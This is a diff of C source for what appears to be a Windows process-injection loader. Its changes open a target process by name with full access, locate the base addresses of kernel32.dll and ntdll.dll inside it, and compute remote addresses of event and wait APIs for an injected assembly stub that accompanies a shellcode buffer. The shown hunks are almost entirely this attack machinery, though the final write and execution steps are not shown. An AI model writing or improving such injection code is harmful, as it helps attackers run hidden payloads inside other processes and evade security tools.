@@ -76,40 +76,37 @@ unsigned char buf[] = {
 };
 
 
-BOOL EnumProcess(wchar_t *lpProcessName, _Out_ HANDLE *hProcess) {
+BOOL EnumProcess(wchar_t* lpProcessName, HANDLE* hProcess) {
 
 	HANDLE hSnapShot = NULL;
 	PROCESSENTRY32W ProcEntry = { 0 };
 	ProcEntry.dwSize = sizeof(PROCESSENTRY32W);
 	hSnapShot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
 
-	if (hSnapShot == INVALID_HANDLE_VALUE) { 
-		printf("[!] CreateToolhelp32Snapshot failed \n"); 
-		CloseHandle(hSnapShot); 
-		return FALSE; 
+	if (hSnapShot == INVALID_HANDLE_VALUE) {
+		printf("[!] CreateToolhelp32Snapshot failed \n");
+		CloseHandle(hSnapShot);
+		return FALSE;
 	}
 
-	if (!Process32FirstW(hSnapShot, &ProcEntry)) { 
-		printf("[!] Process32FirstW failed \n"); 
-		CloseHandle(hSnapShot); 
-		return FALSE; 
+	if (Process32FirstW(hSnapShot, &ProcEntry)) {
+
+		do {
+			if (_wcsicmp(ProcEntry.szExeFile, lpProcessName) == 0) {
+				*hProcess = OpenProcess(PROCESS_ALL_ACCESS, FALSE ,ProcEntry.th32ProcessID);
+				if (*hProcess != NULL) {
+					CloseHandle(hSnapShot);
+					return TRUE;
+				}
+				else {
+					printf("[!] OpenProcess failed with error %lu \n", GetLastError()); 
+					CloseHandle(hSnapShot); 
+					return FALSE;
+				}
+			}
+		} while (Process32NextW(hSnapShot, &ProcEntry) == TRUE);
 	}
 
-	do {
-		if (_wcsicmp(lpProcessName, ProcEntry.szExeFile) == 0) {
-			*hProcess = OpenProcess(
-				PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ |
-				PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION,
-				FALSE, ProcEntry.th32ProcessID);
-			if (*hProcess != NULL) { 
-				CloseHandle(hSnapShot); 
-				return TRUE; 
-			}
-			else {
-				printf("[!] OpenProcess failed with error %lu \n", GetLastError()); CloseHandle(hSnapShot); return FALSE;
-			}
-		}
-	} while (!Process32NextW(hSnapShot, &ProcEntry));
 	printf("[!] Process %ls not found \n", lpProcessName);
 	CloseHandle(hSnapShot);
 	return FALSE;
@@ -129,6 +126,39 @@ int findpattern(const unsigned char* data, size_t DataSize, unsigned char byteva
 	}
 	return -1;
 }
+
+
+//test matching but modole base
+uint64_t GetModuleBase(HANDLE hProc, const wchar_t* lpModuleName) {
+
+	DWORD pid = GetProcessId(hProc);
+	if (pid == 0) {
+		printf("[!] GetProcessId failed: %lu\n", GetLastError());
+		return 0;
+	}
+
+	MODULEENTRY32W ModeEntry = { 0 };
+	ModeEntry.dwSize = sizeof(MODULEENTRY32W);
+	
+	HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE  | TH32CS_SNAPMODULE32, 0);
+	if (hSnapshot == INVALID_HANDLE_VALUE) {
+		printf("[!] CreateToolhelp32Snapshot failed \n");
+		CloseHandle(hSnapshot);
+		return 0;
+	}
+	uint64_t base = 0;
+	if (Module32FirstW(hSnapshot, &ModeEntry)) {
+		do {
+			if (_wcsicmp(ModeEntry.szModule, lpModuleName) == 0) {
+				base = (uint64_t)ModeEntry.modBaseAddr;
+				break;
+			}
+		} while (Module32NextW(hSnapshot, &ModeEntry) == TRUE);
+	}
+	CloseHandle(hSnapshot);
+	return base;
+}
+
 
 // enumerate the target process module - different baseaddress
 uint64_t GetNtdllBase(HANDLE hProc, const wchar_t* lpModuleName) {
@@ -159,8 +189,8 @@ BOOL TO_RemoteWaitProxyInjection(_In_ HANDLE hProcess) {
 	printf("[#] Resolving remote api calls \n");
 	HMODULE LocalhNtdll = GetModuleHandleW(L"ntdll.dll");	
 	HMODULE LocalKernel32 = GetModuleHandleW(L"kernel32.dll");
-	uint64_t remotekernel32 = GetNtdllBase(hProcess, L"kernel32.dll");
-	uint64_t remotentdll = GetNtdllBase(hProcess, L"ntdll.dll");
+	uint64_t remotekernel32 = GetModuleBase(hProcess, L"kernel32.dll");
+	uint64_t remotentdll = GetModuleBase(hProcess, L"ntdll.dll");
 
 	uint64_t createeventw_offset = (uint64_t)GetProcAddress(LocalKernel32, "CreateEventW") - (uint64_t)LocalKernel32;
 	uint64_t setevent_offset = (uint64_t)GetProcAddress(LocalKernel32, "SetEvent") - (uint64_t)LocalKernel32;
@@ -172,12 +202,12 @@ BOOL TO_RemoteWaitProxyInjection(_In_ HANDLE hProcess) {
 	uint64_t remote_createeventw_offset = remotekernel32 + createeventw_offset;
 	uint64_t remote_setevent_offset = remotekernel32 + setevent_offset;
 
-	printf("[+]\t remote process kernel32.dll offset is %llu", remotekernel32);
-	printf("[+]\t remote process ntdll.dll offset is %llu", remotentdll);
-	printf("[+]\t remote process CreateEventW API offet is %llu", createeventw_offset);
-	printf("[+]\t remote process SetEvent API offset is %llu", setevent_offset);
-	printf("[+]\t remote process RtlRegisterWait API offset is %llu", remote_rtlregisterwait_offset);
-	printf("[+]\t remote process RtlDeregisterWaitEx API offset is %llu", remote_rtlderegisterwaite_offset);
+	printf("[+]\t remote process kernel32.dll base is 0x%llX \n", remotekernel32);
+	printf("[+]\t remote process ntdll.dll base is 0x%llX \n", remotentdll);
+	printf("[+]\t remote process CreateEventW API offet is %llu \n", createeventw_offset);
+	printf("[+]\t remote process SetEvent API offset is %llu \n", setevent_offset);
+	printf("[+]\t remote process RtlRegisterWait API offset is %llu \n", remote_rtlregisterwait_offset);
+	printf("[+]\t remote process RtlDeregisterWaitEx API offset is %llu \n", remote_rtlderegisterwaite_offset);
 
 	// find pattern for each 
 	int offset_cew = findpattern(asm_Stub, sizeof(asm_Stub), 0x11);
